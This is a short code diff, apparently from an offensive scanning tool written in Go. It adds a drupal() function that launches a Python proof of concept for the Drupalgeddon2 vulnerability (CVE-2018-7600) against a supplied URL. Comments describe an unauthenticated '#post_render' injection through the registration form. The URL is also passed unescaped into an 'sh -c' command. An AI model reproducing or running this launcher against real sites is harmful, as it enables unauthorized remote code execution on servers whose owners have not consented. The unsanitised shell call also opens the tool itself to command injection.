@@ -65,6 +65,30 @@ fmt.Println(out_str)
 
 
 
+func drupal( url string)  {
+
+
+//using python by line cmd to trigger exploit in url (CVE-2018-7600 Drupalgeddon2)
+//unauthenticated: injects '#post_render' in the register form and reads the output in-band
+
+
+cmd := fmt.Sprintf("python3 pocs/cve_2018_7600.py %s",  url)
+
+//fmt.Println(cmd)
+
+c := exec.Command("sh" , "-c" ,  cmd)
+out , err_combined := c.CombinedOutput()
+if err_combined != nil { fmt.Println(err_combined);return}
+
+out_str := string(out)
+
+fmt.Println(out_str)
+
+}
+
+
+
+
 func gitea( url string)  {
 
 
